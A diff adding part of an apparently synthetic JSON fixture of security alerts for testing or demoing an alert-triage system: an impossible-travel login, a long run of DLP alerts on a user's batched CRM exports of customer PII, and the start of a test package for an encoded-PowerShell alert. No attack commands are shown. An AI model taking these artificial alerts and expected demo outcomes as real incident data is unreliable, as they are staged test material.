+        "securityContext": {
+          "asn": 13335,
+          "asOrg": "Corp-SG-Egress-VPN",
+          "isProxy": false
+        },
+        "authenticationContext": {
+          "credentialType": "MFA_PUSH",
+          "authenticationStep": 2
+        },
+        "debugContext": {
+          "debugData": {
+            "threatSuspected": "true",
+            "impossibleTravelDistanceKm": 3805,
+            "timeDeltaMinutes": 10.2
+          }
+        },
+        "outcome": {
+          "result": "SUCCESS"
+        }
+      }
+    },
+    {
+      "id": "ALERT-501",
+      "timestamp": "2026-12-04T23:12:40+08:00",
+      "source": "Cloud DLP / CASB",
+      "rule": "DLP_BULK_CUSTOMER_EXPORT",
+      "severity": "medium",
+      "host": "LAPTOP-MKT-18",
+      "user": "zhao.mkt",
+      "srcIp": "10.0.12.18",
+      "dstIp": "—",
+      "detail": "policy=DLP-PII-BULK-004 | app=CorpCRM | action=export_csv | batch=8 | cumulative_records=8 | external_egress=false",
+      "raw_log": {
+        "schema_ref": "mahialjaber/SOC-Log-Analysis-Datasets:dlp_events.log",
+        "event_time": "2026-12-04T23:12:40+08:00",
+        "policy_id": "DLP-PII-BULK-004",
+        "application": "CorpCRM-SaaS",
+        "actor_email": "zhao.mkt@corp.com",
+        "source_host": "LAPTOP-MKT-18",
+        "source_ip": "10.0.12.18",
+        "operation": "report.export.csv",
+        "data_classification": [
+          "PII_PHONE",
+          "CUSTOMER_ACCOUNT_ID"
+        ],
+        "batch_record_count": 8,
+        "cumulative_record_count": 8,
+        "user_30d_daily_avg_records": 15,
+        "external_share_detected": false,
+        "usb_or_cloud_upload_detected": false
+      }
+    },
+    {
+      "id": "ALERT-502",
+      "timestamp": "2026-12-04T23:12:41.300000+08:00",
+      "source": "Cloud DLP / CASB",
+      "rule": "DLP_BULK_CUSTOMER_EXPORT",
+      "severity": "medium",
+      "host": "LAPTOP-MKT-18",
+      "user": "zhao.mkt",
+      "srcIp": "10.0.12.18",
+      "dstIp": "—",
+      "detail": "policy=DLP-PII-BULK-004 | app=CorpCRM | action=export_csv | batch=8 | cumulative_records=16 | external_egress=false",
+      "raw_log": {
+        "schema_ref": "mahialjaber/SOC-Log-Analysis-Datasets:dlp_events.log",
+        "event_time": "2026-12-04T23:12:41.300000+08:00",
+        "policy_id": "DLP-PII-BULK-004",
+        "application": "CorpCRM-SaaS",
+        "actor_email": "zhao.mkt@corp.com",
+        "source_host": "LAPTOP-MKT-18",
+        "source_ip": "10.0.12.18",
+        "operation": "report.export.csv",
+        "data_classification": [
+          "PII_PHONE",
+          "CUSTOMER_ACCOUNT_ID"
+        ],
+        "batch_record_count": 8,
+        "cumulative_record_count": 16,
+        "user_30d_daily_avg_records": 15,
+        "external_share_detected": false,
+        "usb_or_cloud_upload_detected": false
+      }
+    },
+    {
+      "id": "ALERT-503",
+      "timestamp": "2026-12-04T23:12:42.600000+08:00",
+      "source": "Cloud DLP / CASB",
+      "rule": "DLP_BULK_CUSTOMER_EXPORT",
+      "severity": "medium",
+      "host": "LAPTOP-MKT-18",
+      "user": "zhao.mkt",
+      "srcIp": "10.0.12.18",
+      "dstIp": "—",
+      "detail": "policy=DLP-PII-BULK-004 | app=CorpCRM | action=export_csv | batch=8 | cumulative_records=24 | external_egress=false",
+      "raw_log": {
+        "schema_ref": "mahialjaber/SOC-Log-Analysis-Datasets:dlp_events.log",
+        "event_time": "2026-12-04T23:12:42.600000+08:00",
+        "policy_id": "DLP-PII-BULK-004",
+        "application": "CorpCRM-SaaS",
+        "actor_email": "zhao.mkt@corp.com",
+        "source_host": "LAPTOP-MKT-18",
+        "source_ip": "10.0.12.18",
+        "operation": "report.export.csv",
+        "data_classification": [
+          "PII_PHONE",
+          "CUSTOMER_ACCOUNT_ID"
+        ],
+        "batch_record_count": 8,
+        "cumulative_record_count": 24,
+        "user_30d_daily_avg_records": 15,
+        "external_share_detected": false,
+        "usb_or_cloud_upload_detected": false
+      }
+    },
+    {
+      "id": "ALERT-504",
+      "timestamp": "2026-12-04T23:12:43.900000+08:00",
+      "source": "Cloud DLP / CASB",
+      "rule": "DLP_BULK_CUSTOMER_EXPORT",
+      "severity": "medium",
+      "host": "LAPTOP-MKT-18",
+      "user": "zhao.mkt",
+      "srcIp": "10.0.12.18",
+      "dstIp": "—",
+      "detail": "policy=DLP-PII-BULK-004 | app=CorpCRM | action=export_csv | batch=8 | cumulative_records=32 | external_egress=false",
+      "raw_log": {
+        "schema_ref": "mahialjaber/SOC-Log-Analysis-Datasets:dlp_events.log",
+        "event_time": "2026-12-04T23:12:43.900000+08:00",
+        "policy_id": "DLP-PII-BULK-004",
+        "application": "CorpCRM-SaaS",
+        "actor_email": "zhao.mkt@corp.com",
+        "source_host": "LAPTOP-MKT-18",
+        "source_ip": "10.0.12.18",
+        "operation": "report.export.csv",
+        "data_classification": [
+          "PII_PHONE",
+          "CUSTOMER_ACCOUNT_ID"
+        ],
+        "batch_record_count": 8,
+        "cumulative_record_count": 32,
+        "user_30d_daily_avg_records": 15,
+        "external_share_detected": false,
+        "usb_or_cloud_upload_detected": false
+      }
+    },
+    {
+      "id": "ALERT-505",
+      "timestamp": "2026-12-04T23:12:45.200000+08:00",
+      "source": "Cloud DLP / CASB",
+      "rule": "DLP_BULK_CUSTOMER_EXPORT",
+      "severity": "medium",
+      "host": "LAPTOP-MKT-18",
+      "user": "zhao.mkt",
+      "srcIp": "10.0.12.18",
+      "dstIp": "—",
+      "detail": "policy=DLP-PII-BULK-004 | app=CorpCRM | action=export_csv | batch=8 | cumulative_records=40 | external_egress=false",
+      "raw_log": {
+        "schema_ref": "mahialjaber/SOC-Log-Analysis-Datasets:dlp_events.log",
+        "event_time": "2026-12-04T23:12:45.200000+08:00",
+        "policy_id": "DLP-PII-BULK-004",
+        "application": "CorpCRM-SaaS",
+        "actor_email": "zhao.mkt@corp.com",
+        "source_host": "LAPTOP-MKT-18",
+        "source_ip": "10.0.12.18",
+        "operation": "report.export.csv",
+        "data_classification": [
+          "PII_PHONE",
+          "CUSTOMER_ACCOUNT_ID"
+        ],
+        "batch_record_count": 8,
+        "cumulative_record_count": 40,
+        "user_30d_daily_avg_records": 15,
+        "external_share_detected": false,
+        "usb_or_cloud_upload_detected": false
+      }
+    },
+    {
+      "id": "ALERT-506",
+      "timestamp": "2026-12-04T23:12:46.500000+08:00",
+      "source": "Cloud DLP / CASB",
+      "rule": "DLP_BULK_CUSTOMER_EXPORT",
+      "severity": "medium",
+      "host": "LAPTOP-MKT-18",
+      "user": "zhao.mkt",
+      "srcIp": "10.0.12.18",
+      "dstIp": "—",
+      "detail": "policy=DLP-PII-BULK-004 | app=CorpCRM | action=export_csv | batch=8 | cumulative_records=48 | external_egress=false",
+      "raw_log": {
+        "schema_ref": "mahialjaber/SOC-Log-Analysis-Datasets:dlp_events.log",
+        "event_time": "2026-12-04T23:12:46.500000+08:00",
+        "policy_id": "DLP-PII-BULK-004",
+        "application": "CorpCRM-SaaS",
+        "actor_email": "zhao.mkt@corp.com",
+        "source_host": "LAPTOP-MKT-18",
+        "source_ip": "10.0.12.18",
+        "operation": "report.export.csv",
+        "data_classification": [
+          "PII_PHONE",
+          "CUSTOMER_ACCOUNT_ID"
+        ],
+        "batch_record_count": 8,
+        "cumulative_record_count": 48,
+        "user_30d_daily_avg_records": 15,
+        "external_share_detected": false,
+        "usb_or_cloud_upload_detected": false
+      }
+    },
+    {
+      "id": "ALERT-507",
+      "timestamp": "2026-12-04T23:12:47.800000+08:00",
+      "source": "Cloud DLP / CASB",
+      "rule": "DLP_BULK_CUSTOMER_EXPORT",
+      "severity": "medium",
+      "host": "LAPTOP-MKT-18",
+      "user": "zhao.mkt",
+      "srcIp": "10.0.12.18",
+      "dstIp": "—",
+      "detail": "policy=DLP-PII-BULK-004 | app=CorpCRM | action=export_csv | batch=8 | cumulative_records=56 | external_egress=false",
+      "raw_log": {
+        "schema_ref": "mahialjaber/SOC-Log-Analysis-Datasets:dlp_events.log",
+        "event_time": "2026-12-04T23:12:47.800000+08:00",
+        "policy_id": "DLP-PII-BULK-004",
+        "application": "CorpCRM-SaaS",
+        "actor_email": "zhao.mkt@corp.com",
+        "source_host": "LAPTOP-MKT-18",
+        "source_ip": "10.0.12.18",
+        "operation": "report.export.csv",
+        "data_classification": [
+          "PII_PHONE",
+          "CUSTOMER_ACCOUNT_ID"
+        ],
+        "batch_record_count": 8,
+        "cumulative_record_count": 56,
+        "user_30d_daily_avg_records": 15,
+        "external_share_detected": false,
+        "usb_or_cloud_upload_detected": false
+      }
+    },
+    {
+      "id": "ALERT-508",
+      "timestamp": "2026-12-04T23:12:49.100000+08:00",
+      "source": "Cloud DLP / CASB",
+      "rule": "DLP_BULK_CUSTOMER_EXPORT",
+      "severity": "medium",
+      "host": "LAPTOP-MKT-18",
+      "user": "zhao.mkt",
+      "srcIp": "10.0.12.18",
+      "dstIp": "—",
+      "detail": "policy=DLP-PII-BULK-004 | app=CorpCRM | action=export_csv | batch=8 | cumulative_records=64 | external_egress=false",
+      "raw_log": {
+        "schema_ref": "mahialjaber/SOC-Log-Analysis-Datasets:dlp_events.log",
+        "event_time": "2026-12-04T23:12:49.100000+08:00",
+        "policy_id": "DLP-PII-BULK-004",
+        "application": "CorpCRM-SaaS",
+        "actor_email": "zhao.mkt@corp.com",
+        "source_host": "LAPTOP-MKT-18",
+        "source_ip": "10.0.12.18",
+        "operation": "report.export.csv",
+        "data_classification": [
+          "PII_PHONE",
+          "CUSTOMER_ACCOUNT_ID"
+        ],
+        "batch_record_count": 8,
+        "cumulative_record_count": 64,
+        "user_30d_daily_avg_records": 15,
+        "external_share_detected": false,
+        "usb_or_cloud_upload_detected": false
+      }
+    },
+    {
+      "id": "ALERT-509",
+      "timestamp": "2026-12-04T23:12:50.400000+08:00",
+      "source": "Cloud DLP / CASB",
+      "rule": "DLP_BULK_CUSTOMER_EXPORT",
+      "severity": "medium",
+      "host": "LAPTOP-MKT-18",
+      "user": "zhao.mkt",
+      "srcIp": "10.0.12.18",
+      "dstIp": "—",
+      "detail": "policy=DLP-PII-BULK-004 | app=CorpCRM | action=export_csv | batch=8 | cumulative_records=72 | external_egress=false",
+      "raw_log": {
+        "schema_ref": "mahialjaber/SOC-Log-Analysis-Datasets:dlp_events.log",
+        "event_time": "2026-12-04T23:12:50.400000+08:00",
+        "policy_id": "DLP-PII-BULK-004",
+        "application": "CorpCRM-SaaS",
+        "actor_email": "zhao.mkt@corp.com",
+        "source_host": "LAPTOP-MKT-18",
+        "source_ip": "10.0.12.18",
+        "operation": "report.export.csv",
+        "data_classification": [
+          "PII_PHONE",
+          "CUSTOMER_ACCOUNT_ID"
+        ],
+        "batch_record_count": 8,
+        "cumulative_record_count": 72,
+        "user_30d_daily_avg_records": 15,
+        "external_share_detected": false,
+        "usb_or_cloud_upload_detected": false
+      }
+    },
+    {
+      "id": "ALERT-510",
+      "timestamp": "2026-12-04T23:12:51.700000+08:00",
+      "source": "Cloud DLP / CASB",
+      "rule": "DLP_BULK_CUSTOMER_EXPORT",
+      "severity": "medium",
+      "host": "LAPTOP-MKT-18",
+      "user": "zhao.mkt",
+      "srcIp": "10.0.12.18",
+      "dstIp": "—",
+      "detail": "policy=DLP-PII-BULK-004 | app=CorpCRM | action=export_csv | batch=8 | cumulative_records=80 | external_egress=false",
+      "raw_log": {
+        "schema_ref": "mahialjaber/SOC-Log-Analysis-Datasets:dlp_events.log",
+        "event_time": "2026-12-04T23:12:51.700000+08:00",
+        "policy_id": "DLP-PII-BULK-004",
+        "application": "CorpCRM-SaaS",
+        "actor_email": "zhao.mkt@corp.com",
+        "source_host": "LAPTOP-MKT-18",
+        "source_ip": "10.0.12.18",
+        "operation": "report.export.csv",
+        "data_classification": [
+          "PII_PHONE",
+          "CUSTOMER_ACCOUNT_ID"
+        ],
+        "batch_record_count": 8,
+        "cumulative_record_count": 80,
+        "user_30d_daily_avg_records": 15,
+        "external_share_detected": false,
+        "usb_or_cloud_upload_detected": false
+      }
+    },
+    {
+      "id": "ALERT-511",
+      "timestamp": "2026-12-04T23:12:53+08:00",
+      "source": "Cloud DLP / CASB",
+      "rule": "DLP_BULK_CUSTOMER_EXPORT",
+      "severity": "medium",
+      "host": "LAPTOP-MKT-18",
+      "user": "zhao.mkt",
+      "srcIp": "10.0.12.18",
+      "dstIp": "—",
+      "detail": "policy=DLP-PII-BULK-004 | app=CorpCRM | action=export_csv | batch=8 | cumulative_records=88 | external_egress=false",
+      "raw_log": {
+        "schema_ref": "mahialjaber/SOC-Log-Analysis-Datasets:dlp_events.log",
+        "event_time": "2026-12-04T23:12:53+08:00",
+        "policy_id": "DLP-PII-BULK-004",
+        "application": "CorpCRM-SaaS",
+        "actor_email": "zhao.mkt@corp.com",
+        "source_host": "LAPTOP-MKT-18",
+        "source_ip": "10.0.12.18",
+        "operation": "report.export.csv",
+        "data_classification": [
+          "PII_PHONE",
+          "CUSTOMER_ACCOUNT_ID"
+        ],
+        "batch_record_count": 8,
+        "cumulative_record_count": 88,
+        "user_30d_daily_avg_records": 15,
+        "external_share_detected": false,
+        "usb_or_cloud_upload_detected": false
+      }
+    },
+    {
+      "id": "ALERT-512",
+      "timestamp": "2026-12-04T23:12:54.300000+08:00",
+      "source": "Cloud DLP / CASB",
+      "rule": "DLP_BULK_CUSTOMER_EXPORT",
+      "severity": "medium",
+      "host": "LAPTOP-MKT-18",
+      "user": "zhao.mkt",
+      "srcIp": "10.0.12.18",
+      "dstIp": "—",
+      "detail": "policy=DLP-PII-BULK-004 | app=CorpCRM | action=export_csv | batch=8 | cumulative_records=96 | external_egress=false",
+      "raw_log": {
+        "schema_ref": "mahialjaber/SOC-Log-Analysis-Datasets:dlp_events.log",
+        "event_time": "2026-12-04T23:12:54.300000+08:00",
+        "policy_id": "DLP-PII-BULK-004",
+        "application": "CorpCRM-SaaS",
+        "actor_email": "zhao.mkt@corp.com",
+        "source_host": "LAPTOP-MKT-18",
+        "source_ip": "10.0.12.18",
+        "operation": "report.export.csv",
+        "data_classification": [
+          "PII_PHONE",
+          "CUSTOMER_ACCOUNT_ID"
+        ],
+        "batch_record_count": 8,
+        "cumulative_record_count": 96,
+        "user_30d_daily_avg_records": 15,
+        "external_share_detected": false,
+        "usb_or_cloud_upload_detected": false
+      }
+    },
+    {
+      "id": "ALERT-513",
+      "timestamp": "2026-12-04T23:12:55.600000+08:00",
+      "source": "Cloud DLP / CASB",
+      "rule": "DLP_BULK_CUSTOMER_EXPORT",
+      "severity": "medium",
+      "host": "LAPTOP-MKT-18",
+      "user": "zhao.mkt",
+      "srcIp": "10.0.12.18",
+      "dstIp": "—",
+      "detail": "policy=DLP-PII-BULK-004 | app=CorpCRM | action=export_csv | batch=8 | cumulative_records=104 | external_egress=false",
+      "raw_log": {
+        "schema_ref": "mahialjaber/SOC-Log-Analysis-Datasets:dlp_events.log",
+        "event_time": "2026-12-04T23:12:55.600000+08:00",
+        "policy_id": "DLP-PII-BULK-004",
+        "application": "CorpCRM-SaaS",
+        "actor_email": "zhao.mkt@corp.com",
+        "source_host": "LAPTOP-MKT-18",
+        "source_ip": "10.0.12.18",
+        "operation": "report.export.csv",
+        "data_classification": [
+          "PII_PHONE",
+          "CUSTOMER_ACCOUNT_ID"
+        ],
+        "batch_record_count": 8,
+        "cumulative_record_count": 104,
+        "user_30d_daily_avg_records": 15,
+        "external_share_detected": false,
+        "usb_or_cloud_upload_detected": false
+      }
+    },
+    {
+      "id": "ALERT-514",
+      "timestamp": "2026-12-04T23:12:56.900000+08:00",
+      "source": "Cloud DLP / CASB",
+      "rule": "DLP_BULK_CUSTOMER_EXPORT",
+      "severity": "medium",
+      "host": "LAPTOP-MKT-18",
+      "user": "zhao.mkt",
+      "srcIp": "10.0.12.18",
+      "dstIp": "—",
+      "detail": "policy=DLP-PII-BULK-004 | app=CorpCRM | action=export_csv | batch=8 | cumulative_records=112 | external_egress=false",
+      "raw_log": {
+        "schema_ref": "mahialjaber/SOC-Log-Analysis-Datasets:dlp_events.log",
+        "event_time": "2026-12-04T23:12:56.900000+08:00",
+        "policy_id": "DLP-PII-BULK-004",
+        "application": "CorpCRM-SaaS",
+        "actor_email": "zhao.mkt@corp.com",
+        "source_host": "LAPTOP-MKT-18",
+        "source_ip": "10.0.12.18",
+        "operation": "report.export.csv",
+        "data_classification": [
+          "PII_PHONE",
+          "CUSTOMER_ACCOUNT_ID"
+        ],
+        "batch_record_count": 8,
+        "cumulative_record_count": 112,
+        "user_30d_daily_avg_records": 15,
+        "external_share_detected": false,
+        "usb_or_cloud_upload_detected": false
+      }
+    },
+    {
+      "id": "ALERT-515",
+      "timestamp": "2026-12-04T23:12:58.200000+08:00",
+      "source": "Cloud DLP / CASB",
+      "rule": "DLP_BULK_CUSTOMER_EXPORT",
+      "severity": "medium",
+      "host": "LAPTOP-MKT-18",
+      "user": "zhao.mkt",
+      "srcIp": "10.0.12.18",
+      "dstIp": "—",
+      "detail": "policy=DLP-PII-BULK-004 | app=CorpCRM | action=export_csv | batch=8 | cumulative_records=120 | external_egress=false",
+      "raw_log": {
+        "schema_ref": "mahialjaber/SOC-Log-Analysis-Datasets:dlp_events.log",
+        "event_time": "2026-12-04T23:12:58.200000+08:00",
+        "policy_id": "DLP-PII-BULK-004",
+        "application": "CorpCRM-SaaS",
+        "actor_email": "zhao.mkt@corp.com",
+        "source_host": "LAPTOP-MKT-18",
+        "source_ip": "10.0.12.18",
+        "operation": "report.export.csv",
+        "data_classification": [
+          "PII_PHONE",
+          "CUSTOMER_ACCOUNT_ID"
+        ],
+        "batch_record_count": 8,
+        "cumulative_record_count": 120,
+        "user_30d_daily_avg_records": 15,
+        "external_share_detected": false,
+        "usb_or_cloud_upload_detected": false
+      }
+    },
+    {
+      "id": "ALERT-516",
+      "timestamp": "2026-12-04T23:12:59.500000+08:00",
+      "source": "Cloud DLP / CASB",
+      "rule": "DLP_BULK_CUSTOMER_EXPORT",
+      "severity": "medium",
+      "host": "LAPTOP-MKT-18",
+      "user": "zhao.mkt",
+      "srcIp": "10.0.12.18",
+      "dstIp": "—",
+      "detail": "policy=DLP-PII-BULK-004 | app=CorpCRM | action=export_csv | batch=8 | cumulative_records=128 | external_egress=false",
+      "raw_log": {
+        "schema_ref": "mahialjaber/SOC-Log-Analysis-Datasets:dlp_events.log",
+        "event_time": "2026-12-04T23:12:59.500000+08:00",
+        "policy_id": "DLP-PII-BULK-004",
+        "application": "CorpCRM-SaaS",
+        "actor_email": "zhao.mkt@corp.com",
+        "source_host": "LAPTOP-MKT-18",
+        "source_ip": "10.0.12.18",
+        "operation": "report.export.csv",
+        "data_classification": [
+          "PII_PHONE",
+          "CUSTOMER_ACCOUNT_ID"
+        ],
+        "batch_record_count": 8,
+        "cumulative_record_count": 128,
+        "user_30d_daily_avg_records": 15,
+        "external_share_detected": false,
+        "usb_or_cloud_upload_detected": false
+      }
+    },
+    {
+      "id": "ALERT-517",
+      "timestamp": "2026-12-04T23:13:00.800000+08:00",
+      "source": "Cloud DLP / CASB",
+      "rule": "DLP_BULK_CUSTOMER_EXPORT",
+      "severity": "medium",
+      "host": "LAPTOP-MKT-18",
+      "user": "zhao.mkt",
+      "srcIp": "10.0.12.18",
+      "dstIp": "—",
+      "detail": "policy=DLP-PII-BULK-004 | app=CorpCRM | action=export_csv | batch=8 | cumulative_records=136 | external_egress=false",
+      "raw_log": {
+        "schema_ref": "mahialjaber/SOC-Log-Analysis-Datasets:dlp_events.log",
+        "event_time": "2026-12-04T23:13:00.800000+08:00",
+        "policy_id": "DLP-PII-BULK-004",
+        "application": "CorpCRM-SaaS",
+        "actor_email": "zhao.mkt@corp.com",
+        "source_host": "LAPTOP-MKT-18",
+        "source_ip": "10.0.12.18",
+        "operation": "report.export.csv",
+        "data_classification": [
+          "PII_PHONE",
+          "CUSTOMER_ACCOUNT_ID"
+        ],
+        "batch_record_count": 8,
+        "cumulative_record_count": 136,
+        "user_30d_daily_avg_records": 15,
+        "external_share_detected": false,
+        "usb_or_cloud_upload_detected": false
+      }
+    },
+    {
+      "id": "ALERT-518",
+      "timestamp": "2026-12-04T23:13:02.100000+08:00",
+      "source": "Cloud DLP / CASB",
+      "rule": "DLP_BULK_CUSTOMER_EXPORT",
+      "severity": "medium",
+      "host": "LAPTOP-MKT-18",
+      "user": "zhao.mkt",
+      "srcIp": "10.0.12.18",
+      "dstIp": "—",
+      "detail": "policy=DLP-PII-BULK-004 | app=CorpCRM | action=export_csv | batch=8 | cumulative_records=144 | external_egress=false",
+      "raw_log": {
+        "schema_ref": "mahialjaber/SOC-Log-Analysis-Datasets:dlp_events.log",
+        "event_time": "2026-12-04T23:13:02.100000+08:00",
+        "policy_id": "DLP-PII-BULK-004",
+        "application": "CorpCRM-SaaS",
+        "actor_email": "zhao.mkt@corp.com",
+        "source_host": "LAPTOP-MKT-18",
+        "source_ip": "10.0.12.18",
+        "operation": "report.export.csv",
+        "data_classification": [
+          "PII_PHONE",
+          "CUSTOMER_ACCOUNT_ID"
+        ],
+        "batch_record_count": 8,
+        "cumulative_record_count": 144,
+        "user_30d_daily_avg_records": 15,
+        "external_share_detected": false,
+        "usb_or_cloud_upload_detected": false
+      }
+    },
+    {
+      "id": "ALERT-519",
+      "timestamp": "2026-12-04T23:13:03.400000+08:00",
+      "source": "Cloud DLP / CASB",
+      "rule": "DLP_BULK_CUSTOMER_EXPORT",
+      "severity": "medium",
+      "host": "LAPTOP-MKT-18",
+      "user": "zhao.mkt",
+      "srcIp": "10.0.12.18",
+      "dstIp": "—",
+      "detail": "policy=DLP-PII-BULK-004 | app=CorpCRM | action=export_csv | batch=8 | cumulative_records=152 | external_egress=false",
+      "raw_log": {
+        "schema_ref": "mahialjaber/SOC-Log-Analysis-Datasets:dlp_events.log",
+        "event_time": "2026-12-04T23:13:03.400000+08:00",
+        "policy_id": "DLP-PII-BULK-004",
+        "application": "CorpCRM-SaaS",
+        "actor_email": "zhao.mkt@corp.com",
+        "source_host": "LAPTOP-MKT-18",
+        "source_ip": "10.0.12.18",
+        "operation": "report.export.csv",
+        "data_classification": [
+          "PII_PHONE",
+          "CUSTOMER_ACCOUNT_ID"
+        ],
+        "batch_record_count": 8,
+        "cumulative_record_count": 152,
+        "user_30d_daily_avg_records": 15,
+        "external_share_detected": false,
+        "usb_or_cloud_upload_detected": false
+      }
+    },
+    {
+      "id": "ALERT-520",
+      "timestamp": "2026-12-04T23:13:04.700000+08:00",
+      "source": "Cloud DLP / CASB",
+      "rule": "DLP_BULK_CUSTOMER_EXPORT",
+      "severity": "medium",
+      "host": "LAPTOP-MKT-18",
+      "user": "zhao.mkt",
+      "srcIp": "10.0.12.18",
+      "dstIp": "—",
+      "detail": "policy=DLP-PII-BULK-004 | app=CorpCRM | action=export_csv | batch=8 | cumulative_records=160 | external_egress=false",
+      "raw_log": {
+        "schema_ref": "mahialjaber/SOC-Log-Analysis-Datasets:dlp_events.log",
+        "event_time": "2026-12-04T23:13:04.700000+08:00",
+        "policy_id": "DLP-PII-BULK-004",
+        "application": "CorpCRM-SaaS",
+        "actor_email": "zhao.mkt@corp.com",
+        "source_host": "LAPTOP-MKT-18",
+        "source_ip": "10.0.12.18",
+        "operation": "report.export.csv",
+        "data_classification": [
+          "PII_PHONE",
+          "CUSTOMER_ACCOUNT_ID"
+        ],
+        "batch_record_count": 8,
+        "cumulative_record_count": 160,
+        "user_30d_daily_avg_records": 15,
+        "external_share_detected": false,
+        "usb_or_cloud_upload_detected": false
+      }
+    },
+    {
+      "id": "ALERT-521",
+      "timestamp": "2026-12-04T23:13:06+08:00",
+      "source": "Cloud DLP / CASB",
+      "rule": "DLP_BULK_CUSTOMER_EXPORT",
+      "severity": "medium",
+      "host": "LAPTOP-MKT-18",
+      "user": "zhao.mkt",
+      "srcIp": "10.0.12.18",
+      "dstIp": "—",
+      "detail": "policy=DLP-PII-BULK-004 | app=CorpCRM | action=export_csv | batch=8 | cumulative_records=168 | external_egress=false",
+      "raw_log": {
+        "schema_ref": "mahialjaber/SOC-Log-Analysis-Datasets:dlp_events.log",
+        "event_time": "2026-12-04T23:13:06+08:00",
+        "policy_id": "DLP-PII-BULK-004",
+        "application": "CorpCRM-SaaS",
+        "actor_email": "zhao.mkt@corp.com",
+        "source_host": "LAPTOP-MKT-18",
+        "source_ip": "10.0.12.18",
+        "operation": "report.export.csv",
+        "data_classification": [
+          "PII_PHONE",
+          "CUSTOMER_ACCOUNT_ID"
+        ],
+        "batch_record_count": 8,
+        "cumulative_record_count": 168,
+        "user_30d_daily_avg_records": 15,
+        "external_share_detected": false,
+        "usb_or_cloud_upload_detected": false
+      }
+    },
+    {
+      "id": "ALERT-522",
+      "timestamp": "2026-12-04T23:13:07.300000+08:00",
+      "source": "Cloud DLP / CASB",
+      "rule": "DLP_BULK_CUSTOMER_EXPORT",
+      "severity": "medium",
+      "host": "LAPTOP-MKT-18",
+      "user": "zhao.mkt",
+      "srcIp": "10.0.12.18",
+      "dstIp": "—",
+      "detail": "policy=DLP-PII-BULK-004 | app=CorpCRM | action=export_csv | batch=8 | cumulative_records=176 | external_egress=false",
+      "raw_log": {
+        "schema_ref": "mahialjaber/SOC-Log-Analysis-Datasets:dlp_events.log",
+        "event_time": "2026-12-04T23:13:07.300000+08:00",
+        "policy_id": "DLP-PII-BULK-004",
+        "application": "CorpCRM-SaaS",
+        "actor_email": "zhao.mkt@corp.com",
+        "source_host": "LAPTOP-MKT-18",
+        "source_ip": "10.0.12.18",
+        "operation": "report.export.csv",
+        "data_classification": [
+          "PII_PHONE",
+          "CUSTOMER_ACCOUNT_ID"
+        ],
+        "batch_record_count": 8,
+        "cumulative_record_count": 176,
+        "user_30d_daily_avg_records": 15,
+        "external_share_detected": false,
+        "usb_or_cloud_upload_detected": false
+      }
+    },
+    {
+      "id": "ALERT-523",
+      "timestamp": "2026-12-04T23:13:08.600000+08:00",
+      "source": "Cloud DLP / CASB",
+      "rule": "DLP_BULK_CUSTOMER_EXPORT",
+      "severity": "medium",
+      "host": "LAPTOP-MKT-18",
+      "user": "zhao.mkt",
+      "srcIp": "10.0.12.18",
+      "dstIp": "—",
+      "detail": "policy=DLP-PII-BULK-004 | app=CorpCRM | action=export_csv | batch=8 | cumulative_records=184 | external_egress=false",
+      "raw_log": {
+        "schema_ref": "mahialjaber/SOC-Log-Analysis-Datasets:dlp_events.log",
+        "event_time": "2026-12-04T23:13:08.600000+08:00",
+        "policy_id": "DLP-PII-BULK-004",
+        "application": "CorpCRM-SaaS",
+        "actor_email": "zhao.mkt@corp.com",
+        "source_host": "LAPTOP-MKT-18",
+        "source_ip": "10.0.12.18",
+        "operation": "report.export.csv",
+        "data_classification": [
+          "PII_PHONE",
+          "CUSTOMER_ACCOUNT_ID"
+        ],
+        "batch_record_count": 8,
+        "cumulative_record_count": 184,
+        "user_30d_daily_avg_records": 15,
+        "external_share_detected": false,
+        "usb_or_cloud_upload_detected": false
+      }
+    },
+    {
+      "id": "ALERT-524",
+      "timestamp": "2026-12-04T23:13:09.900000+08:00",
+      "source": "Cloud DLP / CASB",
+      "rule": "DLP_BULK_CUSTOMER_EXPORT",
+      "severity": "medium",
+      "host": "LAPTOP-MKT-18",
+      "user": "zhao.mkt",
+      "srcIp": "10.0.12.18",
+      "dstIp": "—",
+      "detail": "policy=DLP-PII-BULK-004 | app=CorpCRM | action=export_csv | batch=8 | cumulative_records=192 | external_egress=false",
+      "raw_log": {
+        "schema_ref": "mahialjaber/SOC-Log-Analysis-Datasets:dlp_events.log",
+        "event_time": "2026-12-04T23:13:09.900000+08:00",
+        "policy_id": "DLP-PII-BULK-004",
+        "application": "CorpCRM-SaaS",
+        "actor_email": "zhao.mkt@corp.com",
+        "source_host": "LAPTOP-MKT-18",
+        "source_ip": "10.0.12.18",
+        "operation": "report.export.csv",
+        "data_classification": [
+          "PII_PHONE",
+          "CUSTOMER_ACCOUNT_ID"
+        ],
+        "batch_record_count": 8,
+        "cumulative_record_count": 192,
+        "user_30d_daily_avg_records": 15,
+        "external_share_detected": false,
+        "usb_or_cloud_upload_detected": false
+      }
+    },
+    {
+      "id": "ALERT-525",
+      "timestamp": "2026-12-04T23:13:11.200000+08:00",
+      "source": "Cloud DLP / CASB",
+      "rule": "DLP_BULK_CUSTOMER_EXPORT",
+      "severity": "medium",
+      "host": "LAPTOP-MKT-18",
+      "user": "zhao.mkt",
+      "srcIp": "10.0.12.18",
+      "dstIp": "—",
+      "detail": "policy=DLP-PII-BULK-004 | app=CorpCRM | action=export_csv | batch=8 | cumulative_records=200 | external_egress=false",
+      "raw_log": {
+        "schema_ref": "mahialjaber/SOC-Log-Analysis-Datasets:dlp_events.log",
+        "event_time": "2026-12-04T23:13:11.200000+08:00",
+        "policy_id": "DLP-PII-BULK-004",
+        "application": "CorpCRM-SaaS",
+        "actor_email": "zhao.mkt@corp.com",
+        "source_host": "LAPTOP-MKT-18",
+        "source_ip": "10.0.12.18",
+        "operation": "report.export.csv",
+        "data_classification": [
+          "PII_PHONE",
+          "CUSTOMER_ACCOUNT_ID"
+        ],
+        "batch_record_count": 8,
+        "cumulative_record_count": 200,
+        "user_30d_daily_avg_records": 15,
+        "external_share_detected": false,
+        "usb_or_cloud_upload_detected": false
+      }
+    }
+  ],
+  "live_test_packages": [
+    {
+      "preset_id": "TEST-PKG-1",
+      "preset_name": "场景 A · 周二常规备份（验证记忆精确命中与自动归档）",
+      "expected_demo_effect": "元数据与语义双路召回运维记忆，UTF-16LE 解码目标为 10.20.8.15 且处于周二 02:00-03:00 窗口，自动归档。",
+      "alert": {
+        "id": "ALERT-LIVE-001",
+        "timestamp": "2026-12-08T02:05:30+08:00",
+        "source": "Endpoint EDR",
+        "rule": "EDR_ENCODED_POWERSHELL",
+        "severity": "high",
+        "host": "JUMP-SERVER-01",
